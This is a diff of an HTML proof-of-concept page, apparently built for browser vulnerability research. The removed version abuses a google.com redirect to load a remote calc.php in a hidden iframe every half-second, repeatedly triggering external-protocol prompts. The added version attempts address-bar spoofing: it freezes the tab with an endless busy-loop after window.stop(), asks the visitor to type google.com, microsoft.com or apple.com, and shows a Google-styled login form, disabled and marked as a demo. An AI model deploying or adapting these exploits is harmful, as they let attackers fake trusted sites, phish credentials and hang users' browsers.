@@ -1,21 +1,132 @@
 <!doctype html>
-<html>
-<head>
-    <style>html { font-family: sans-serif; }</style>
-</head>
-<body>
-    <h1>Client-side redirect by target + Server-side redirect by attacker (calc) via iframe for repeated prompts</h1>
-    <p>Repeated prompts work automatically.</p>
-    <iframe id="calcFrame" style="width:1px;height:1px;"></iframe>
-    <script>
-        var show = () => {
-            // URL di google.com yang melakukan redirect ke attacker.com/calc.php
-            // (Dalam PoC asli, ini adalah URL google.com/url?q=... yang valid)
-            calcFrame.src = 'https://www.google.com/url?q=https%3A%2F%2Faogarantiza.com%2Ffirefox%2Fexternal-protocol%2Fcalc.php&sa=D&sntz=1&usg=AFQjCNEoF7jt2NHEpoTRgtZbbx8F6Na1Gg';
-        }
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>TESTErR</title>
+  </head>
 
-        show()
-        setInterval(show, 500); // Memicu ulang prompt setiap 500ms
+  <body
+    style="
+      margin: 0;
+      padding: 0;
+      background: #fff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+      text-align: center;
+      font-family: system-ui;
+    "
+  >
+    <div>
+      <h1>ADDRESS BAR SPOOFING</h1>
+      <h2>CLICK YOUR REFRESH BUTTON / CTRL + R</h2>
+
+      <p>AND PLEASE TYPE THIS MANUALLY IN THE ADDRESS BAR</p>
+      <h2>google.com, microsoft.com, apple.com</h2>
+
+      <!-- FORM LOGIN DEMO NON-FUNGSIONAL -->
+      <!-- Tidak ada action, tidak ada name, input disabled, tidak ada pengumpulan data -->
+      <div
+        style="
+          margin: 28px auto 0;
+          max-width: 340px;
+          padding: 20px;
+          border: 1px solid #dadce0;
+          border-radius: 10px;
+          background: #fff;
+          text-align: left;
+          box-shadow: 0 1px 3px rgba(0, 0, 0, 0.08);
+        "
+      >
+        <div style="font-size: 22px; font-weight: 600; margin-bottom: 6px;">
+          Demo Login
+        </div>
+        <div style="font-size: 13px; color: #5f6368; margin-bottom: 18px;">
+          Ini hanya demonstrasi visual. Jangan masukkan kredensial asli.
+        </div>
+
+        <label style="display: block; font-size: 13px; margin-bottom: 6px;">
+          Email
+        </label>
+        <input
+          type="email"
+          placeholder="demo@example.com"
+          disabled
+          autocomplete="off"
+          style="
+            width: 100%;
+            box-sizing: border-box;
+            padding: 10px 12px;
+            margin-bottom: 14px;
+            border: 1px solid #dadce0;
+            border-radius: 6px;
+            background: #f8f9fa;
+          "
+        />
+
+        <label style="display: block; font-size: 13px; margin-bottom: 6px;">
+          Password
+        </label>
+        <input
+          type="password"
+          placeholder="••••••••"
+          disabled
+          autocomplete="off"
+          style="
+            width: 100%;
+            box-sizing: border-box;
+            padding: 10px 12px;
+            margin-bottom: 18px;
+            border: 1px solid #dadce0;
+            border-radius: 6px;
+            background: #f8f9fa;
+          "
+        />
+
+        <button
+          type="button"
+          disabled
+          style="
+            width: 100%;
+            padding: 10px 12px;
+            border: 0;
+            border-radius: 6px;
+            background: #1a73e8;
+            color: #fff;
+            font-weight: 600;
+            opacity: 0.6;
+          "
+        >
+          Sign in (demo)
+        </button>
+
+        <div style="font-size: 12px; color: #9aa0a6; margin-top: 12px;">
+          Non-fungsional: input disabled, tanpa action, tanpa name, tanpa penyimpanan data.
+        </div>
+      </div>
+      <!-- END FORM LOGIN DEMO NON-FUNGSIONAL -->
+    </div>
+
+    <script>
+      function freezeChunk(ms) {
+        const end = performance.now() + ms;
+        while (performance.now() < end) {}
+      }
+
+      function loopFreeze() {
+        freezeChunk(120000);
+        setTimeout(loopFreeze, 100);
+      }
+
+      setTimeout(() => {
+        try {
+          window.stop();
+        } catch (e) {}
+
+        loopFreeze();
+      }, 10);
     </script>
-</body>
+  </body>
 </html>
